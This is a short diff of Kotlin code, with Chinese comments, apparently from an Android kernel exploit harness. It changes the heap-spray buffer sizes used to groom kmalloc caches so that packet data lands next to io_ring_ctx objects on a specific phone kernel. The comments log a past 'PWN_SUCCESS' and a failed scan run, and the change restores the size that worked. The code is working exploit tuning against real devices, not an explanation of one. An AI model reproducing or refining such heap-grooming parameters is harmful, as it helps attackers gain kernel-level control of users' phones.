@@ -1401,12 +1401,12 @@ done
             return "env REBIRTH_SCAN=1 REBIRTH_TIMING=1 REBIRTH_DELAYS=${delays[phase % delays.size]} "
         }
         val is515Default = deviceInfo().kernel.startsWith("5.15.")
-        // X60 GT (g240cf8782771)：behind=2048B 让 skb data 落 kmalloc-4k，
-        // 而 io_ring_ctx(1728B) 在 kmalloc-2k，导致 Stage A 命中 rmem=0 后
-        // MSG_PEEK 只读到自己的 'B' 哨兵。QUARANTINE 重试时轮换 behind 尺寸，
-        // 优先 kmalloc-2k 同 cache 档位（512/1024B -> data ~1216/1728B）。
+        // X60 GT (g240cf8782771)：【2026-12-27 实测回退】12/26 13:27 唯一 PWN_SUCCESS
+        // 用 behind=2048B（旧 payload 默认值）；8225930 把首轮改成 512B 后，
+        // 11:23 全量扫描 2781 次零命中、全绿门限全是 rmem=1344 假阳性。
+        // 首轮恢复 2048B 复现实证成功配置，其他尺寸留作 QUARANTINE 重试相位轮换。
         fun agi240ScanEnv(phase: Int): String {
-            val bsz = intArrayOf(512, 1024, 256, 1536, 64, 2048)[phase % 6]
+            val bsz = intArrayOf(2048, 1024, 256, 1536, 64, 512)[phase % 6]
             val p = intArrayOf(2560, 2304, 2816, 2176, 2944)[phase % 5]
             val g = intArrayOf(40, 25, 60, 30, 45)[phase % 5]
             return "env REBIRTH_SCAN=1 REBIRTH_TIMING=1 " +
